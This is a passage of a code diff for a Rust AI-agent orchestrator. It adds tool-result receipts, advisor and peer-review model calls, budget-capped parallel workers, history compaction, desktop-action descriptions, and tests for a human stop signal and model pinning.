+            Err(err) => (
+                EventKind::ToolExecuted,
+                false,
+                format!(
+                    "TOOL_ERROR: {}",
+                    self.sentinel.scrub_observation(&err.to_string())
+                ),
+                Vec::new(),
+            ),
+        };
+
+        let (logged, _) = clip_middle(&output, LEDGER_OUTPUT_CHARS);
+        let payload = if matches!(kind, EventKind::ToolDenied) {
+            json!({ "tool": call.name, "call_id": call.id, "reason": logged })
+        } else {
+            let mut payload = json!({
+                "tool": call.name,
+                "call_id": call.id,
+                "ok": ok,
+                "output": logged,
+                "output_chars": output.chars().count(),
+            });
+            if let Some(receipt) = &receipt {
+                payload["receipt"] = receipt.clone();
+            }
+            payload
+        };
+        let logged_at = self.ledger.append(actor, parent, kind, payload)?.seq;
+        if let Some(mut receipt) = receipt
+            && receipts.len() < MAX_TOOL_EVENTS
+        {
+            receipt["ledger_seq"] = json!(logged_at);
+            receipts.push(receipt);
+        }
+
+        Ok(ToolResult {
+            call_id: call.id.clone(),
+            name: call.name.clone(),
+            ok,
+            output,
+            images,
         })
     }
 
-    /// Forks multiple subagent tasks concurrently across `tokio::task::JoinSet`,
-    /// cloning the parent `PrefixFrame` verbatim so every worker hits Gemini 4's shared KV cache.
+    /// One tool-less model call with its own small system prompt, charged to `budget_actor`.
+    async fn one_shot(
+        &mut self,
+        budget_actor: &str,
+        tier: ElementTier,
+        choice: ModelChoice,
+        system: &str,
+        user_text: String,
+    ) -> Result<OneShot, OrchestratorError> {
+        self.budget.check_can_proceed(&self.config.actor_name)?;
+        let frame = PrefixFrame::new(system, Vec::new(), Vec::new());
+        let request = ModelRequest {
+            tier,
+            thinking_level: choice.effort.unwrap_or(ThinkingLevel::Medium),
+            system_prefix: frame.render_system_prefix(),
+            prefix_fingerprint: frame.fingerprint,
+            messages: vec![Message::text(Role::User, user_text)],
+            hydrated_tools: Vec::new(),
+            tools_disabled: false,
+            choice,
+        };
+        let response = self.adapter.generate(&request).await?;
+        let cost_usd = response
+            .usage
+            .cost_usd(rates_for_model(&response.model_id, tier));
+        // A trip here is reported by the caller's next `check_can_proceed`; the paid text is kept.
+        self.budget
+            .record_cost(budget_actor, cost_usd, response.usage.total_tokens())
+            .ok();
+        Ok(OneShot {
+            text: response.text,
+            usage: response.usage,
+            cost_usd,
+            model_id: response.model_id,
+        })
+    }
+
+    /// Asks the Advisor tier one question about a compact brief (task, last eight messages,
+    /// question) instead of replaying the whole history on the expensive tier.
+    async fn consult_advisor(
+        &mut self,
+        actor: &str,
+        parent: Option<u64>,
+        task: &TaskSpec,
+        turns: &[Message],
+        question: &str,
+        trigger: &str,
+    ) -> Result<OneShot, OrchestratorError> {
+        let tier = self.config.advisor_tier;
+        let question = if question.trim().is_empty() {
+            format!("The agent is stuck ({trigger}). What should it do next?")
+        } else {
+            clip_middle(question, 1_000).0
+        };
+        let brief = format!(
+            "TASK:\n{}\n\nRECENT WORK (oldest first):\n{}\n\nQUESTION:\n{question}",
+            clip_middle(&task.prompt, 2_000).0,
+            render_recent(turns, 8, 600),
+        );
+        let brief_chars = brief.chars().count();
+        // The consult goes to the agent's backend, the one known to work for it, but on the
+        // advisor tier's model: a pinned model or effort belongs to the agent, not its advisor.
+        let choice = ModelChoice {
+            provider: task.choice.provider,
+            ..ModelChoice::default()
+        };
+        let shot = self
+            .one_shot(
+                &format!("{actor}/advisor"),
+                tier,
+                choice,
+                ADVISOR_SYSTEM,
+                brief,
+            )
+            .await?;
+        self.ledger.append(
+            actor,
+            parent,
+            EventKind::AdvisorConsulted,
+            json!({
+                "tier": tier,
+                "trigger": trigger,
+                "question": question,
+                "advice": shot.text,
+                "brief_chars": brief_chars,
+                "model_id": shot.model_id,
+                "usage": shot.usage,
+                "cost_usd": shot.cost_usd,
+            }),
+        )?;
+        Ok(shot)
+    }
+
+    /// Peer review: one Carbon call that reads a finished answer and replies APPROVE or REVISE
+    /// with short notes. The reviewer sees the task and the answer only, never the work history.
+    /// `choice` is the reviewer's own backend, model and effort.
+    pub async fn review_answer(
+        &mut self,
+        reviewer: &str,
+        choice: &ModelChoice,
+        reviewer_focus: &str,
+        task_prompt: &str,
+        answer: &str,
+    ) -> Result<ReviewOutcome, OrchestratorError> {
+        let user_text = format!(
+            "REVIEWER FOCUS: {}\n\nTASK:\n{}\n\nANSWER UNDER REVIEW:\n{}",
+            clip_middle(reviewer_focus, 500).0,
+            clip_middle(task_prompt, 4_000).0,
+            clip_middle(answer, 8_000).0,
+        );
+        self.emit_progress("thinking", reviewer, "Reviewing the answer…", None);
+        let shot = self
+            .one_shot(
+                reviewer,
+                ElementTier::Carbon,
+                choice.clone(),
+                REVIEWER_SYSTEM,
+                user_text,
+            )
+            .await?;
+        let verdict = shot
+            .text
+            .lines()
+            .find(|line| !line.trim().is_empty())
+            .unwrap_or_default()
+            .to_uppercase();
+        // An empty review asks for nothing, so it must not trigger a paid revision.
+        let approved =
+            verdict.is_empty() || (verdict.contains("APPROVE") && !verdict.contains("REVISE"));
+        self.ledger.append(
+            reviewer,
+            None,
+            EventKind::PeerReviewed,
+            json!({
+                "approved": approved,
+                "notes": shot.text,
+                "model_id": shot.model_id,
+                "usage": shot.usage,
+                "cost_usd": shot.cost_usd,
+            }),
+        )?;
+        Ok(ReviewOutcome {
+            approved,
+            notes: shot.text,
+            cost_usd: shot.cost_usd,
+        })
+    }
+
+    /// Forks subagent tasks as `worker-1..n`. See `fork_named_workers`.
     pub async fn fork_workers(
         &mut self,
         parent_task_id: &str,
         subtasks: Vec<TaskSpec>,
     ) -> Result<ForkReport, OrchestratorError> {
+        self.fork_named_workers(parent_task_id, subtasks, &[], &[])
+            .await
+    }
+
+    /// Forks multiple subagent tasks concurrently across `tokio::task::JoinSet`,
+    /// cloning the parent `PrefixFrame` verbatim so every worker hits Gemini 4's shared KV cache.
+    ///
+    /// `names[i]` is the ledger and budget actor of worker `i` (`worker-{i+1}` when absent).
+    /// Each worker may spend at most `per_worker_budget`, and never more than an equal share of
+    /// what the parent has left. A worker that fails is reported with `TaskStatus::Failed`; the
+    /// other workers' results and every worker's spend are kept. Workers named in `read_only`
+    /// run under a read-only Sentinel (advisors: no file writes, no commands).
+    pub async fn fork_named_workers(
+        &mut self,
+        parent_task_id: &str,
+        subtasks: Vec<TaskSpec>,
+        names: &[String],
+        read_only: &[String],
+    ) -> Result<ForkReport, OrchestratorError> {
+        self.budget.check_can_proceed(&self.config.actor_name)?;
         let parent_fp = self.compiler.frame().fingerprint.clone();
         let fork_event = self.ledger.append(
             &self.config.actor_name,
@@ -428,64 +1107,90 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
             }),
         )?;
 
+        let mut worker_limit = self.config.per_worker_budget;
+        // Each worker gets an equal share of what is left, in USD and in tokens.
+        let left = self.budget.snapshot();
+        let workers = subtasks.len().max(1);
+        worker_limit.max_usd = worker_limit
+            .max_usd
+            .min(left.remaining_usd / workers as f64);
+        worker_limit.max_total_tokens = worker_limit
+            .max_total_tokens
+            .min(left.remaining_tokens / workers as u64);
+
         let mut join_set = JoinSet::new();
         for (idx, mut subtask) in subtasks.into_iter().enumerate() {
             subtask.lineage.parent_task_id = Some(parent_task_id.to_owned());
-            if subtask.initial_tier.is_none() {
-                subtask.initial_tier = Some(ElementTier::Hydrogen);
-            }
-            let worker_actor = format!("worker-{}", idx + 1);
+            let worker_actor = names
+                .get(idx)
+                .cloned()
+                .unwrap_or_else(|| format!("worker-{}", idx + 1));
             let adapter = Arc::clone(&self.adapter);
-            let sentinel = self.sentinel.clone();
+            let sentinel = if read_only.contains(&worker_actor) {
+                self.sentinel.read_only()
+            } else {
+                self.sentinel.clone()
+            };
             let tools = self.tools.clone();
             let shared_frame = self.compiler.frame().clone();
             let mut worker_cfg = self.config.clone();
             worker_cfg.actor_name = worker_actor.clone();
-            worker_cfg.budget_limit = self.config.per_worker_budget;
+            worker_cfg.budget_limit = worker_limit;
+            let stop = self.stop.clone();
+            let progress = self.progress.clone();
 
             join_set.spawn(async move {
-                let mut worker_orch = Orchestrator::new(
+                let mut worker = Orchestrator::new(
                     adapter,
                     sentinel,
                     tools,
                     shared_frame,
                     EventLedger::in_memory(),
                     worker_cfg,
-                );
-                let outcome = worker_orch.run_task(&subtask).await?;
-                let entries = worker_orch.ledger().entries().to_vec();
-                Ok::<(usize, String, TaskOutcome, Vec<valence_core::LedgerEntry>), OrchestratorError>(
-                    (idx, worker_actor, outcome, entries),
+                )
+                .with_stop(stop);
+                if let Some(handle) = progress {
+                    worker = worker.with_progress(handle.0);
+                }
+                let result = worker.run_task(&subtask).await;
+                let spent = worker.budget().snapshot();
+                (
+                    idx,
+                    worker_actor,
+                    subtask.id,
+                    result,
+                    worker.ledger().entries().to_vec(),
+                    spent.total_usd,
+                    spent.total_tokens,
                 )
             });
         }
 
         let mut collected = Vec::new();
-        while let Some(res) = join_set.join_next().await {
-            let item = res.map_err(|e| OrchestratorError::WorkerJoin(e.to_string()))??;
-            collected.push(item);
+        // A worker that crashed is reported only after the others' spend and events are kept.
+        let mut crashed = None;
+        while let Some(joined) = join_set.join_next().await {
+            match joined {
+                Ok(done) => collected.push(done),
+                Err(e) => crashed = Some(OrchestratorError::WorkerJoin(e.to_string())),
+            }
         }
-        collected.sort_by_key(|(idx, _, _, _)| *idx);
+        collected.sort_by_key(|item| item.0);
 
         let mut worker_outcomes = Vec::with_capacity(collected.len());
         let mut combined_cost_usd = 0.0;
         let mut shared_prefix_verified = true;
+        let mut budget_trip = None;
 
-        for (_, worker_actor, outcome, entries) in collected {
-            if outcome.prefix_fingerprint != parent_fp {
-                shared_prefix_verified = false;
+        for (_, worker_actor, task_id, result, entries, spent_usd, spent_tokens) in collected {
+            combined_cost_usd += spent_usd;
+            // Spend is recorded as the worker priced it (turn by turn, tier by tier).
+            if let Err(err) = self
+                .budget
+                .record_cost(&worker_actor, spent_usd, spent_tokens)
+            {
+                budget_trip.get_or_insert(err);
             }
-            combined_cost_usd += outcome.total_cost_usd;
-
-            self.budget.record_usage(
-                &worker_actor,
-                outcome
-                    .tier_trajectory
-                    .last()
-                    .copied()
-                    .unwrap_or(ElementTier::Hydrogen),
-                &outcome.total_usage,
-            )?;
 
             for entry in entries {
                 if !matches!(entry.kind, EventKind::TaskStarted) {
@@ -498,7 +1203,42 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
                 }
             }
 
+            let outcome = match result {
+                Ok(outcome) => outcome,
+                Err(err) => {
+                    let reason = self.sentinel.scrub_observation(&err.to_string());
+                    self.ledger.append(
+                        &worker_actor,
+                        Some(fork_event.seq),
+                        EventKind::TaskCompleted,
+                        json!({ "task_id": task_id, "status": TaskStatus::Failed, "answer": reason }),
+                    )?;
+                    TaskOutcome {
+                        task_id,
+                        answer: format!("Worker failed: {reason}"),
+                        prefix_fingerprint: parent_fp.clone(),
+                        total_cost_usd: spent_usd,
+                        status: TaskStatus::Failed,
+                        ..TaskOutcome::default()
+                    }
+                }
+            };
+            if outcome.prefix_fingerprint != parent_fp {
+                shared_prefix_verified = false;
+            }
             worker_outcomes.push(outcome);
+        }
+        if let Some(err) = crashed {
+            return Err(err);
+        }
+
+        if let Some(err) = budget_trip {
+            self.ledger.append(
+                &self.config.actor_name,
+                Some(fork_event.seq),
+                EventKind::BudgetHalted,
+                json!({ "reason": err.to_string(), "results_kept": true }),
+            )?;
         }
 
         Ok(ForkReport {
@@ -509,6 +1249,276 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
             combined_cost_usd,
         })
     }
+}
+
+/// First user message of a task. The lineage header is only sent when the task belongs to a
+/// real mission; for standalone tasks it would repeat the prompt.
+fn opening_message(task: &TaskSpec) -> String {
+    let lineage = &task.lineage;
+    if lineage.mission_id == "mission-default" {
+        return task.prompt.clone();
+    }
+    format!(
+        "[GOAL mission=\"{}\" goal=\"{}\"]\n{}",
+        lineage.mission_title, lineage.goal_title, task.prompt
+    )
+}
+
+fn advisor_schema() -> ToolSchema {
+    ToolSchema {
+        name: ADVISOR_TOOL.to_owned(),
+        description: "Ask a stronger model for a second opinion: when stuck, before a risky or \
+                      irreversible step, or before calling a hard task done. It sees the task \
+                      and your recent work. Costs more than a normal turn; use it sparingly."
+            .to_owned(),
+        parameters: json!({
+            "type": "object",
+            "properties": {
+                "question": {
+                    "type": "string",
+                    "description": "What you need decided, in one or two sentences."
+                }
+            },
+            "required": ["question"]
+        }),
+    }
+}
+
+/// One short line describing a tool call, e.g. `fs.read src/lib.rs ok`.
+fn describe_call(call: &ToolCall, ok: bool) -> String {
+    let text = |key: &str| call.arguments.get(key).and_then(Value::as_str);
+    let mut line = call.name.clone();
+    if let Some(action) = text("action") {
+        line.push('.');
+        line.push_str(action);
+    }
+    let target = [
+        "path", "command", "query", "name", "topic", "tool", "server", "question",
+    ]
+    .iter()
+    .find_map(|key| text(key));
+    if let Some(target) = target {
+        line.push(' ');
+        line.extend(target.chars().take(80));
+    }
+    line.push_str(if ok { " ok" } else { " failed" });
+    line
+}
+
+fn describe_call_live(call: &ToolCall) -> String {
+    let text = |key: &str| call.arguments.get(key).and_then(Value::as_str);
+    if call.name == "computer" {
+        return match text("action").unwrap_or("action") {
+            "focus_window" => {
+                if let Some(title) = text("window_title") {
+                    format!("Focusing window \"{title}\"…")
+                } else {
+                    "Focusing window…".to_owned()
+                }
+            }
+            "sequence" => {
+                let count = call
+                    .arguments
+                    .get("steps")
+                    .and_then(Value::as_array)
+                    .map_or(0, Vec::len);
+                format!("Running {count} desktop actions…")
+            }
+            "click" | "double_click" | "right_click" => {
+                let x = call.arguments.get("x").and_then(Value::as_i64).unwrap_or(0);
+                let y = call.arguments.get("y").and_then(Value::as_i64).unwrap_or(0);
+                format!("Moving cursor to ({x}, {y}) and clicking…")
+            }
+            "move" => {
+                let x = call.arguments.get("x").and_then(Value::as_i64).unwrap_or(0);
+                let y = call.arguments.get("y").and_then(Value::as_i64).unwrap_or(0);
+                format!("Moving cursor to ({x}, {y})…")
+            }
+            "drag" => {
+                let x1 = call
+                    .arguments
+                    .get("from_x")
+                    .and_then(Value::as_i64)
+                    .unwrap_or(0);
+                let y1 = call
+                    .arguments
+                    .get("from_y")
+                    .and_then(Value::as_i64)
+                    .unwrap_or(0);
+                let x2 = call
+                    .arguments
+                    .get("to_x")
+                    .and_then(Value::as_i64)
+                    .unwrap_or(0);
+                let y2 = call
+                    .arguments
+                    .get("to_y")
+                    .and_then(Value::as_i64)
+                    .unwrap_or(0);
+                format!("Dragging cursor ({x1}, {y1}) -> ({x2}, {y2})…")
+            }
+            "hotkey" => {
+                let keys = call
+                    .arguments
+                    .get("keys")
+                    .and_then(Value::as_array)
+                    .map(|arr| {
+                        arr.iter()
+                            .filter_map(Value::as_str)
+                            .collect::<Vec<_>>()
+                            .join("+")
+                    })
+                    .unwrap_or_default();
+                format!("Pressing {keys}…")
+            }
+            "key" => format!("Pressing key {}…", text("key").unwrap_or("")),
+            "type_text" => "Typing text…".to_owned(),
+            "scroll" => "Scrolling screen…".to_owned(),
+            "screenshot" | "snapshot" => "Looking at screen…".to_owned(),
+            other => format!("Desktop: {other}…"),
+        };
+    }
+    let summary = describe_call(call, true);
+    format!("Running {}…", summary.trim_end_matches(" ok"))
+}
+
+fn is_direct_computer_control_done(calls: &[ToolCall]) -> bool {
+    !calls.is_empty()
+        && calls.iter().all(|call| {
+            if call.name != "computer" {
+                return false;
+            }
+            if call.arguments.get("done").and_then(Value::as_bool) == Some(false) {
+                return false;
+            }
+            matches!(
+                call.arguments.get("action").and_then(Value::as_str),
+                Some(
+                    "open_url"
+                        | "open_app"
+                        | "focus_window"
+                        | "sequence"
+                        | "move"
+                        | "click"
+                        | "double_click"
+                        | "right_click"
+                        | "drag"
+                        | "scroll"
+                        | "type_text"
+                        | "key"
+                        | "hotkey"
+                        | "wait"
+                )
+            )
+        })
+}
+
+/// Keeps the first two thirds and the last third of `max` characters and reports how many
+/// characters were cut. `max = 0` disables clipping.
+fn clip_middle(text: &str, max: usize) -> (String, u64) {
+    let total = text.chars().count();
+    if max == 0 || total <= max {
+        return (text.to_owned(), 0);
+    }
+    let head = max * 2 / 3;
+    let tail = max - head;
+    let cut = total - max;
+    let mut out: String = text.chars().take(head).collect();
+    out.push_str(&format!(
+        "\n[... {cut} chars elided; narrow the request to see them ...]\n"
+    ));
+    out.extend(text.chars().skip(total - tail));
+    (out, cut as u64)
+}
+
+fn message_chars(message: &Message) -> usize {
+    message.text.len()
+        + message
+            .tool_calls
+            .iter()
+            .map(|call| call.arguments.to_string().len())
+            .sum::<usize>()
+        + message
+            .tool_results
+            .iter()
+            .map(|result| result.output.len())
+            .sum::<usize>()
+}
+
+fn history_chars(turns: &[Message]) -> usize {
+    turns.iter().map(message_chars).sum()
+}
+
+/// Replaces tool output and large string arguments outside the `keep_recent` newest messages
+/// with a one-line stub. Returns the characters removed. Call/result pairing is untouched.
+// ponytail: prune only, no model-written summary. Add a rolling summary if agents start
+// re-reading files they already read.
+fn compact_history(turns: &mut [Message], keep_recent: usize) -> u64 {
+    const KEEP_BELOW: usize = 200;
+    let cutoff = turns.len().saturating_sub(keep_recent);
+    let mut saved = 0usize;
+    for message in &mut turns[..cutoff] {
+        for result in &mut message.tool_results {
+            // Advice was paid for and cannot be fetched again for free: keep it.
+            if result.name != ADVISOR_TOOL && result.output.len() > KEEP_BELOW {
+                let stub = format!(
+                    "[{} chars of {} output dropped to save context; run the tool again if needed]",
+                    result.output.len(),
+                    result.name
+                );
+                saved += result.output.len().saturating_sub(stub.len());
+                result.output = stub;
+            }
+        }
+        for call in &mut message.tool_calls {
+            let Some(arguments) = call.arguments.as_object_mut() else {
+                continue;
+            };
+            for value in arguments.values_mut() {
+                let len = value.as_str().map_or(0, str::len);
+                if len > KEEP_BELOW {
+                    // Not counted as saved: an adapter that replays the raw model turn (for
+                    // thought signatures) sends the original arguments again.
+                    *value = Value::String(format!("[{len} chars dropped to save context]"));
+                }
+            }
+        }
+    }
+    saved as u64
+}
+
+/// Renders the newest `count` messages as plain text, each part clipped to `per_message` chars.
+fn render_recent(turns: &[Message], count: usize, per_message: usize) -> String {
+    let mut out = String::new();
+    for message in &turns[turns.len().saturating_sub(count)..] {
+        if !message.text.is_empty() {
+            let who = match message.role {
+                Role::Model => "agent",
+                Role::Tool => "tool",
+                Role::User | Role::System => "user",
+            };
+            out.push_str(&format!(
+                "{who}: {}\n",
+                clip_middle(&message.text, per_message).0
+            ));
+        }
+        for call in &message.tool_calls {
+            out.push_str(&format!(
+                "agent called {} {}\n",
+                call.name,
+                clip_middle(&call.arguments.to_string(), per_message).0
+            ));
+        }
+        for result in &message.tool_results {
+            out.push_str(&format!(
+                "{} {}: {}\n",
+                result.name,
+                if result.ok { "ok" } else { "failed" },
+                clip_middle(&result.output, per_message).0
+            ));
+        }
+    }
+    out
 }
 
 #[cfg(test)]
@@ -657,8 +1667,33 @@ mod tests {
             orch.ledger().entries().len()
         );
 
+        // The write left a receipt: a new file (no hash before), the hash of what was written,
+        // and the ledger entry that holds the same receipt. The model saw none of it.
+        let written = outcome
+            .receipts
+            .iter()
+            .find(|r| r["kind"] == "file")
+            .expect("a receipt for the file write");
+        assert_eq!(written["path"], "ok.txt");
+        assert!(written["before_sha256"].is_null());
+        assert_eq!(
+            written["after_sha256"],
+            "f6e09cc89f85dcd21d987a4c4af142fe5bbb741de93d375af548f1d4f1d2063b"
+        );
+        let logged = orch
+            .ledger()
+            .entries()
+            .iter()
+            .find(|e| Some(e.seq) == written["ledger_seq"].as_u64())
+            .expect("the ledger entry the receipt points to");
+        assert_eq!(
+            logged.payload["receipt"]["after_sha256"],
+            written["after_sha256"]
+        );
+
         // Verify PrefixFrame stayed invariant across all 6 model requests!
         let reqs = adapter.recorded_requests();
+        assert!(!format!("{reqs:?}").contains("after_sha256"));
         assert_eq!(reqs.len(), 6);
         assert!(
             reqs.iter()
@@ -715,6 +1750,8 @@ mod tests {
                 initial_tier: None,
                 requires_verification: false,
                 max_turns: 4,
+                prior_turns: Vec::new(),
+                choice: ModelChoice::default(),
             },
             TaskSpec {
                 id: "sub-2".to_owned(),
@@ -723,11 +1760,954 @@ mod tests {
                 initial_tier: None,
                 requires_verification: false,
                 max_turns: 4,
+                prior_turns: Vec::new(),
+                choice: ModelChoice::default(),
             },
         ];
 
         let report = orch.fork_workers("parent-1", subtasks).await.unwrap();
         assert!(report.shared_prefix_verified);
         assert_eq!(report.worker_outcomes.len(), 2);
+    }
+
+    fn reply(text: &str, calls: Vec<ToolCall>) -> ModelResponse {
+        ModelResponse {
+            text: text.to_owned(),
+            tool_calls: calls,
+            usage: TokenUsage {
+                input_tokens: 1000,
+                cached_input_tokens: 0,
+                output_tokens: 50,
+                thinking_tokens: 0,
+            },
+            model_id: "mock".to_owned(),
+        }
+    }
+
+    fn call(id: &str, name: &str, arguments: serde_json::Value) -> ToolCall {
+        ToolCall {
+            id: id.to_owned(),
+            name: name.to_owned(),
+            arguments,
+        }
+    }
+
+    fn mk_orch(
+        dir: &std::path::Path,
+        script: Vec<ModelResponse>,
+        config: OrchestratorConfig,
+    ) -> (Arc<MockScriptedAdapter>, Orchestrator<MockScriptedAdapter>) {
+        let sentinel = Sentinel::for_workspace(dir).unwrap();
+        let tools = ToolRegistry::with_standard_tools(dir);
+        let frame = mk_frame(&tools);
+        let adapter = Arc::new(MockScriptedAdapter::new(script));
+        let orch = Orchestrator::new(
+            Arc::clone(&adapter),
+            sentinel,
+            tools,
+            frame,
+            EventLedger::in_memory(),
+            config,
+        );
+        (adapter, orch)
+    }
+
+    /// Answers from a script. Once the script is used up a call never returns, like a model
+    /// that is still thinking.
+    struct StallingAdapter {
+        script: std::sync::Mutex<Vec<ModelResponse>>,
+        calls: tokio::sync::watch::Sender<usize>,
+    }
+
+    impl ModelAdapter for StallingAdapter {
+        fn generate<'a>(
+            &'a self,
+            _request: &'a ModelRequest,
+        ) -> valence_gemini::ModelAdapterFuture<'a> {
+            Box::pin(async move {
+                let next = {
+                    let mut script = self.script.lock().unwrap();
+                    (!script.is_empty()).then(|| script.remove(0))
+                };
+                self.calls.send_modify(|calls| *calls += 1);
+                match next {
+                    Some(response) => Ok(response),
+                    None => std::future::pending().await,
+                }
+            })
+        }
+    }
+
+    #[tokio::test]
+    async fn a_stop_cuts_the_model_call_and_keeps_what_already_ran() {
+        let dir = tempdir().unwrap();
+        let sentinel = Sentinel::for_workspace(dir.path()).unwrap();
+        let tools = ToolRegistry::with_standard_tools(dir.path());
+        let frame = mk_frame(&tools);
+        let write = json!({"action": "write", "path": "kept.txt", "content": "done"});
+        let adapter = Arc::new(StallingAdapter {
+            script: std::sync::Mutex::new(vec![reply("", vec![call("1", "fs", write)])]),
+            calls: tokio::sync::watch::Sender::new(0),
+        });
+        let stop = StopSignal::default();
+        let mut orch = Orchestrator::new(
+            Arc::clone(&adapter),
+            sentinel,
+            tools,
+            frame,
+            EventLedger::in_memory(),
+            OrchestratorConfig::default(),
+        )
+        .with_stop(stop.clone());
+
+        // The person presses Stop while the second model call is in flight.
+        let mut calls = adapter.calls.subscribe();
+        let press_stop = async {
+            calls.wait_for(|calls| *calls == 2).await.unwrap();
+            stop.stop();
+        };
+        let task = TaskSpec::new("t-stop", "Write, then think");
+        let (outcome, ()) = tokio::join!(orch.run_task(&task), press_stop);
+        let outcome = outcome.unwrap();
+
+        assert_eq!(outcome.status, TaskStatus::Stopped);
+        assert_eq!(outcome.answer, STOPPED_ANSWER);
+        // The step before the stop ran, is logged and has its receipt.
+        assert_eq!(outcome.turns_executed, 1);
+        assert_eq!(
+            std::fs::read_to_string(dir.path().join("kept.txt")).unwrap(),
+            "done"
+        );
+        assert_eq!(outcome.receipts.len(), 1);
+        let entries = orch.ledger().entries();
+        assert!(entries.iter().any(|e| e.kind == EventKind::ToolExecuted));
+        let last = entries.last().unwrap();
+        assert_eq!(last.kind, EventKind::TaskCompleted);
+        assert_eq!(last.payload["status"], json!(TaskStatus::Stopped));
+
+        // A signal that has fired stops a later task before it calls the model at all.
+        let again = orch
+            .run_task(&TaskSpec::new("t-stop-2", "More"))
+            .await
+            .unwrap();
+        assert_eq!(again.status, TaskStatus::Stopped);
+        assert_eq!(*adapter.calls.borrow(), 2);
+    }
+
+    #[tokio::test]
+    async fn a_stop_cuts_desktop_input_that_has_started() {
+        let dir = tempdir().unwrap();
+        let mut sentinel = Sentinel::for_workspace(dir.path()).unwrap();
+        sentinel.grant(CapabilityGrant::ComputerUseControl);
+        let mut tools = ToolRegistry::new();
+        // Live mode; a lone `wait` sends no input, so the test never touches the desktop.
+        tools.register(valence_tools::ComputerTool::new(dir.path(), false));
+        let frame = mk_frame(&tools);
+        let wait = json!({"action": "wait", "ms": 5_000});
+        let adapter = Arc::new(MockScriptedAdapter::new(vec![
+            reply("", vec![call("1", "computer", wait)]),
+            reply("never reached", Vec::new()),
+        ]));
+        let stop = StopSignal::default();
+        let mut orch = Orchestrator::new(
+            adapter,
+            sentinel,
+            tools,
+            frame,
+            EventLedger::in_memory(),
+            OrchestratorConfig::default(),
+        )
+        .with_stop(stop.clone());
+
+        let press_stop = async {
+            tokio::time::sleep(std::time::Duration::from_millis(100)).await;
+            stop.stop();
+        };
+        let started = std::time::Instant::now();
+        let task = TaskSpec::new("t-cut", "Wait on the desktop");
+        let (outcome, ()) = tokio::join!(orch.run_task(&task), press_stop);
+
+        assert!(started.elapsed() < std::time::Duration::from_secs(2));
+        assert_eq!(outcome.unwrap().status, TaskStatus::Stopped);
+        let cut = orch
+            .ledger()
+            .entries()
+            .iter()
+            .find(|e| e.kind == EventKind::ToolExecuted)
+            .unwrap();
+        assert_eq!(cut.payload["ok"], false);
+        assert!(
+            cut.payload["output"]
+                .as_str()
+                .unwrap()
+                .contains("desktop input cut: stopped")
+        );
+    }
+
+    fn has_event(orch: &Orchestrator<MockScriptedAdapter>, wanted: &EventKind) -> bool {
+        orch.ledger().entries().iter().any(|e| &e.kind == wanted)
+    }
+
+    #[tokio::test]
+    async fn a_pinned_choice_rides_on_every_request_and_leaves_the_prefix_alone() {
+        use valence_core::Provider;
+        let dir = tempdir().unwrap();
+        let config = || OrchestratorConfig {
+            advisor: AdvisorMode::OnDemand,
+            ..OrchestratorConfig::default()
+        };
+        let script = || {
+            vec![
+                reply(
+                    "",
+                    vec![call("1", ADVISOR_TOOL, json!({"question": "Ok?"}))],
+                ),
+                reply("Yes.", Vec::new()),
+                reply("Done.", Vec::new()),
+                reply("APPROVE", Vec::new()),
+            ]
+        };
+        let pinned = ModelChoice {
+            provider: Some(Provider::ClaudeCode),
+            model: Some("opus".to_owned()),
+            effort: Some(ThinkingLevel::Extra),
+        };
+        let reviewer = ModelChoice {
+            provider: Some(Provider::CodexCli),
+            ..ModelChoice::default()
+        };
+
+        let (adapter, mut orch) = mk_orch(dir.path(), script(), config());
+        let mut task = TaskSpec::new("t-pin", "Tidy up");
+        task.choice = pinned.clone();
+        orch.run_task(&task).await.unwrap();
+        orch.review_answer("rev", &reviewer, "risks", "Tidy up", "Done.")
+            .await
+            .unwrap();
+        let reqs = adapter.recorded_requests();
+
+        // Worker turns: the pin as given; the tier still says Hydrogen but the model is fixed.
+        for worker_turn in [&reqs[0], &reqs[2]] {
+            assert_eq!(worker_turn.choice, pinned);
+            assert_eq!(worker_turn.thinking_level, ThinkingLevel::Extra);
+            assert_eq!(worker_turn.model_id(), "opus");
+        }
+        // Advisor consult: same backend, but the advisor tier's model and the default effort.
+        assert_eq!(reqs[1].choice.provider, Some(Provider::ClaudeCode));
+        assert_eq!(reqs[1].model_id(), ElementTier::Neon.model_id());
+        assert_eq!(reqs[1].thinking_level, ThinkingLevel::Medium);
+        // Peer review: the reviewer's own choice.
+        assert_eq!(reqs[3].choice, reviewer);
+
+        // Without a pin the effort follows the tier, and the prefix is byte-identical.
+        let (plain, mut orch) = mk_orch(dir.path(), script(), config());
+        orch.run_task(&TaskSpec::new("t-auto", "Tidy up"))
+            .await
+            .unwrap();
+        let auto = plain.recorded_requests();
+        assert_eq!(auto[0].choice, ModelChoice::default());
+        assert_eq!(auto[0].thinking_level, ThinkingLevel::Low);
+        assert_eq!(auto[0].model_id(), ElementTier::Hydrogen.model_id());
+        assert_eq!(auto[0].prefix_fingerprint, reqs[0].prefix_fingerprint);
+        assert_eq!(auto[0].system_prefix, reqs[0].system_prefix);
+    }
+
+    #[tokio::test]
+    async fn advisor_tool_is_one_compact_neon_call_charged_to_its_own_actor() {
+        let dir = tempdir().unwrap();
+        let config = OrchestratorConfig {
+            advisor: AdvisorMode::OnDemand,
+            ..OrchestratorConfig::default()
+        };
+        let script = vec![
+            reply(
+                "",
+                vec![call(
+                    "1",
+                    ADVISOR_TOOL,
+                    json!({"question": "Delete or keep?"}),
+                )],
+            ),
+            reply("Keep it; ask the human first.", Vec::new()),
+            reply("Kept.", Vec::new()),
+        ];
+        let (adapter, mut orch) = mk_orch(dir.path(), script, config);
+
+        let outcome = orch
+            .run_task(&TaskSpec::new("t-adv", "Tidy up"))
+            .await
+            .unwrap();
+        assert_eq!(outcome.answer, "Kept.");
+        assert_eq!(outcome.advisor_calls, 1);
+        assert_eq!(outcome.turns_executed, 2);
+        assert_eq!(outcome.total_usage.input_tokens, 3000);
+
+        let reqs = adapter.recorded_requests();
+        assert!(
+            reqs[0]
+                .hydrated_tools
+                .iter()
+                .any(|t| t.name == ADVISOR_TOOL)
+        );
+        // The consult is one message on Neon with no tools and its own small system prompt.
+        assert_eq!(reqs[1].tier, ElementTier::Neon);
+        assert_eq!(reqs[1].messages.len(), 1);
+        assert!(reqs[1].hydrated_tools.is_empty());
+        assert!(reqs[1].messages[0].text.contains("Delete or keep?"));
+        assert!(reqs[1].system_prefix.len() < reqs[0].system_prefix.len());
+        // The advice comes back to the worker as the tool result.
